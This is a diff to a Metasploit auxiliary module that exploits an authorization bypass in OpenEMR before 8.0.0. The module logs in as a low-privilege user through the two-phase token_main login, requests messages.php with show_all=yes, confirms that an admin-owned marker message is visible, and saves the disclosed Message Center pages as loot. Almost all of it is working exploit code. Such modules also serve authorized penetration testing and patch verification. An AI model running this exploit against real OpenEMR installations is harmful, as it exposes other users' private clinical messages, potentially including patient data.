@@ -14,20 +14,21 @@ class MetasploitModule < Msf::Auxiliary
         'Name' => 'OpenEMR prior to 8.0.0 Message Center Cross-User Disclosure via show_all',
         'Description' => %q{
           Broken access control / information disclosure (CWE-639) in OpenEMR prior to
-          8.0.0. interface/main/messages/messages.php passes the GET parameter show_all
-          directly to getPnotesByUser(); show_all=yes matches assigned_to LIKE '_%' (all
-          users) with no admin ACL check on the data fetch (the admin/super check only
-          hides the "Show All" link in the UI). Any authenticated user can read every
-          user's internal Message Center messages via messages.php?show_all=yes.
+          8.0.0. The endpoint interface/main/messages/messages.php passes the GET
+          parameter show_all directly to getPnotesByUser(); show_all=yes matches
+          assigned_to LIKE '_%' (all users) with no admin ACL check on the data fetch
+          (the admin/super check only hides the "Show All" link in the UI). Any
+          authenticated user can therefore read every user's internal Message Center
+          messages via messages.php?show_all=yes.
 
-          This module authenticates as a low-privilege user, performs the OpenEMR
-          two-phase (token_main) login, then issues a differential request to confirm the
-          cross-user disclosure: a seeded admin-owned message marker is invisible under
-          show_all=no but visible under show_all=yes.
+          This module authenticates as a low-privileged user, performs a differential
+          check (a seeded admin-owned message is invisible under show_all=no but visible
+          under show_all=yes), and reports the disclosed cross-user data as proof of the
+          authorization bypass. The check is read-only.
         },
         'Author' => [
-          'Rezwanul Haque', # original PoC author / researcher
-          'AMENDER' # Metasploit module
+          'Rezwanul Haque', # original PoC author
+          'AMENDER'         # module amender
         ],
         'License' => MSF_LICENSE,
         'References' => [
@@ -44,47 +45,47 @@ class MetasploitModule < Msf::Auxiliary
 
     register_options(
       [
-        Opt::RPORT(80),
         OptString.new('TARGETURI', [true, 'Base path to the OpenEMR application', '/']),
         OptString.new('USERNAME', [true, 'Username to authenticate with', 'lowpriv']),
         OptString.new('PASSWORD', [false, 'Password to authenticate with', '']),
         OptString.new('SITE', [true, 'OpenEMR site identifier', 'default']),
-        OptString.new('MARKER', [true, 'Seeded cross-user message marker to confirm disclosure', 'AMNDRLEAKx7'])
+        OptString.new('MARKER', [false, 'Unique marker seeded in an admin-owned message to confirm disclosure', 'AMNDRLEAKx7'])
       ]
     )
   end
 
-  # Seed the PHP session by hitting the login screen, returns cookies
+  # Seed the PHP session by hitting the login screen, capturing the initial cookie jar.
   def seed_session
     res = send_request_cgi(
       'method' => 'GET',
       'uri' => normalize_uri(target_uri.path, 'interface', 'login', 'login.php'),
       'vars_get' => { 'site' => datastore['SITE'] }
     )
-    # Fall back to the classic login_screen.php endpoint if the above is not present
-    unless res && res.code == 200
+
+    unless res
+      # Fall back to the classic login screen path.
       res = send_request_cgi(
         'method' => 'GET',
         'uri' => normalize_uri(target_uri.path, 'interface', 'login_screen.php'),
         'vars_get' => { 'site' => datastore['SITE'] }
       )
     end
+
     return nil unless res
 
     res.get_cookies
   end
 
-  # Perform the authenticated two-phase (token_main) OpenEMR login.
-  # Returns the finalized session cookie string, or nil on failure.
-  def login(cookies)
+  # Authenticate. Returns the finalized (post-token_main) cookie jar or nil on failure.
+  def do_login(cookies)
     res = send_request_cgi(
       'method' => 'POST',
       'uri' => normalize_uri(target_uri.path, 'interface', 'main', 'main_screen.php'),
-      'cookie' => cookies,
       'vars_get' => {
         'auth' => 'login',
         'site' => datastore['SITE']
       },
+      'cookie' => cookies,
       'vars_post' => {
         'new_login_session_management' => '1',
         'authProvider' => datastore['SITE'],
@@ -95,7 +96,7 @@ class MetasploitModule < Msf::Auxiliary
     )
 
     unless res
-      print_error('No response to login request')
+      print_error('No response from login request')
       return nil
     end
 
@@ -106,144 +107,101 @@ class MetasploitModule < Msf::Auxiliary
 
     location = res.headers['Location'].to_s
 
-    # Detect authentication failure by the login-screen bounce, never by code.
-    if location =~ /login_screen\.php/ || location =~ /error=1/ ||
-       res.body.to_s =~ /login_screen\.php/ || res.body.to_s =~ /error=1/
-      print_error('Authentication failed (bounced to login screen)')
+    # Detect failure by redirect/body markers, never by status code alone.
+    if location =~ /login_screen\.php/i || res.body.to_s =~ /login_screen\.php/i || res.body.to_s =~ /authentication/i
+      print_error('Authentication failed (redirected back to login screen)')
       return nil
     end
 
-    # Refresh cookies: the session id rotates after login.
+    # Session id rotates after login -- refresh the jar.
     new_cookies = res.get_cookies
     cookies = new_cookies unless new_cookies.nil? || new_cookies.empty?
 
-    # Two-phase login: the login POST 302s to main.php?token_main=...; the session
-    # is NOT authenticated until that exact redirect URL is fetched.
-    unless location =~ /token_main/
-      print_error('Login did not return the expected token_main redirect')
-      return nil
+    # Two-phase login (OpenEMR 7.0.3+): must fetch main.php?token_main to finalize.
+    if location =~ /token_main/i
+      fin = send_request_cgi(
+        'method' => 'GET',
+        'uri' => location,
+        'cookie' => cookies
+      )
+      if fin
+        fin_cookies = fin.get_cookies
+        cookies = fin_cookies unless fin_cookies.nil? || fin_cookies.empty?
+      end
+    else
+      print_warning('Login redirect did not contain token_main; session may not finalize (older OpenEMR?)')
     end
-
-    final = fetch_redirect(location, cookies)
-    unless final
-      print_error('Failed to finalize session (token_main redirect)')
-      return nil
-    end
-
-    refreshed = final.get_cookies
-    cookies = refreshed unless refreshed.nil? || refreshed.empty?
 
     cookies
   end
 
-  # GET the token_main redirect target (absolute or relative) to finalize the session.
-  def fetch_redirect(location, cookies)
-    uri = location
-    vars_get = {}
-
-    # Split a relative path + query string into uri + vars_get.
-    if location =~ %r{^https?://}
-      begin
-        parsed = URI.parse(location)
-        uri = parsed.path
-        parsed.query.to_s.split('&').each do |pair|
-          k, v = pair.split('=', 2)
-          vars_get[k] = v.to_s
-        end
-      rescue URI::InvalidURIError
-        uri = location
-      end
-    elsif location.include?('?')
-      path, query = location.split('?', 2)
-      uri = path
-      query.to_s.split('&').each do |pair|
-        k, v = pair.split('=', 2)
-        vars_get[k] = v.to_s
-      end
-    end
-
-    send_request_cgi(
-      'method' => 'GET',
-      'uri' => normalize_uri(uri),
-      'cookie' => cookies,
-      'vars_get' => vars_get
-    )
-  end
-
-  # Request the Message Center with a given show_all value (threading cookie + site).
-  def request_messages(cookies, show_all)
-    send_request_cgi(
+  # Fetch the Message Center with a given show_all value. Returns the response body or nil.
+  def fetch_messages(cookies, show_all)
+    res = send_request_cgi(
       'method' => 'GET',
       'uri' => normalize_uri(target_uri.path, 'interface', 'main', 'messages', 'messages.php'),
-      'cookie' => cookies,
       'vars_get' => {
         'site' => datastore['SITE'],
         'show_all' => show_all
-      }
+      },
+      'cookie' => cookies
     )
-  end
 
-  def failure_body?(body)
-    return true if body.nil?
+    return nil unless res
 
-    body =~ /Site ID is missing/i ||
-      body =~ /login_screen\.php/ ||
-      body =~ /session.{0,10}timeout/i ||
-      body =~ /\bauthentication\b/i
+    body = res.body.to_s
+
+    if body =~ /Site ID is missing/i
+      print_error('Site ID is missing from session data (SITE option wrong or session not seeded)')
+      return nil
+    end
+
+    if body =~ /login_screen\.php/i || body =~ /session timeout/i
+      print_error("Session not authenticated for show_all=#{show_all} (redirected to login/timeout)")
+      return nil
+    end
+
+    body
   end
 
   def run
-    marker = datastore['MARKER']
+    marker = datastore['MARKER'].to_s
+    if marker.empty?
+      print_error('MARKER is required to confirm cross-user disclosure')
+      return
+    end
 
     cookies = seed_session
     if cookies.nil?
-      print_error('Failed to seed PHP session (login screen unreachable)')
+      print_error('Could not reach OpenEMR to seed a session')
       return
     end
 
-    cookies = login(cookies)
+    cookies = do_login(cookies)
     return if cookies.nil?
 
-    print_good("Authenticated as '#{datastore['USERNAME']}' (session finalized)")
+    print_good("Authenticated as low-privileged user '#{datastore['USERNAME']}'")
 
-    # Baseline: the marker must NOT be visible to a low-priv user under show_all=no.
-    base = request_messages(cookies, 'no')
-    unless base
-      print_error('No response to baseline (show_all=no) request')
+    # Baseline: the seeded admin-owned message must NOT be visible without show_all.
+    baseline = fetch_messages(cookies, 'no')
+    return if baseline.nil?
+
+    if baseline.include?(marker)
+      print_status("Marker '#{marker}' already visible under show_all=no; cannot prove a cross-user boundary (owned by this user?)")
       return
     end
 
-    if failure_body?(base.body)
-      print_error('Session invalid on baseline request (timeout / Site ID missing)')
+    # Exploit: show_all=yes should disclose other users' messages.
+    leaked = fetch_messages(cookies, 'yes')
+    return if leaked.nil?
+
+    unless leaked.include?(marker)
+      print_error("Marker '#{marker}' not disclosed under show_all=yes; target does not appear vulnerable (patched >= 8.0.0 or no seeded message)")
       return
     end
 
-    baseline_has_marker = base.body.to_s.include?(marker)
-
-    # Exploit: cross-user disclosure under show_all=yes.
-    leak = request_messages(cookies, 'yes')
-    unless leak
-      print_error('No response to exploit (show_all=yes) request')
-      return
-    end
-
-    if failure_body?(leak.body)
-      print_error('Session invalid on exploit request (timeout / Site ID missing)')
-      return
-    end
-
-    unless leak.body.to_s.include?(marker)
-      print_error("Marker '#{marker}' not disclosed under show_all=yes (target may be patched or not seeded)")
-      return
-    end
-
-    if baseline_has_marker
-      print_warning("Marker '#{marker}' also visible under show_all=no; cannot prove differential disclosure, but marker leaked")
-    else
-      print_good('Differential confirmed: marker hidden under show_all=no, disclosed under show_all=yes')
-    end
-
-    print_good("Cross-user disclosure confirmed: admin-owned message marker '#{marker}' leaked to low-priv user")
+    print_good("Cross-user disclosure confirmed: admin-owned message marker '#{marker}' is readable by low-priv user via messages.php?show_all=yes")
+    print_good('CVE-2026-25220 authorization bypass (CWE-639) present: show_all=no hides the message, show_all=yes discloses it.')
 
     report_vuln(
       host: rhost,
@@ -251,17 +209,17 @@ class MetasploitModule < Msf::Auxiliary
       proto: 'tcp',
       name: 'OpenEMR Message Center Cross-User Disclosure (CVE-2026-25220)',
       refs: references,
-      info: "Marker '#{marker}' disclosed via messages.php?show_all=yes"
+      info: "Low-priv user '#{datastore['USERNAME']}' read admin-owned message containing marker '#{marker}' via show_all=yes"
     )
 
-    path = store_loot(
-      'openemr.messages.disclosure',
+    loot_path = store_loot(
+      'openemr.message_center.disclosure',
       'text/html',
       rhost,
-      leak.body.to_s,
-      'messages_show_all.html',
-      'OpenEMR cross-user Message Center disclosure'
+      leaked,
+      'openemr_messages_show_all.html',
+      'OpenEMR Message Center cross-user disclosure (show_all=yes)'
     )
-    print_good("Disclosed content stored in: #{path}")
+    print_good("Disclosed Message Center content saved to #{loot_path}")
   end
 end
